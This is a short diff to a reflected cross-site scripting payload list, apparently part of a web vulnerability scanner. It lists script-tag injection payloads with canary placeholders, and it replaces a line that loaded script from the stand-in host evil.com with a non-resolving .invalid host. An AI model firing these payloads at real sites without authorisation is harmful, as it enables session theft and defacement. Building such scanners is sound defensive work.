@@ -1,10 +1,12 @@
 # Reflected XSS Payloads
 # {{CANARY}} will be replaced with a unique canary token
+# These payloads are only checked for reflection, so any host they name is a
+# .invalid name, which never resolves. Never name a real domain here.
 
 # === Basic Script Tags ===
 <script>alert('{{CANARY}}')</script>
 <script>alert(String.fromCharCode(88,83,83))</script>
-<script src=//evil.com></script>
+<script src=//{{CANARY}}.fastxss.invalid></script>
 <script>alert`{{CANARY}}`</script>
 <script>confirm('{{CANARY}}')</script>
 <script>prompt('{{CANARY}}')</script>
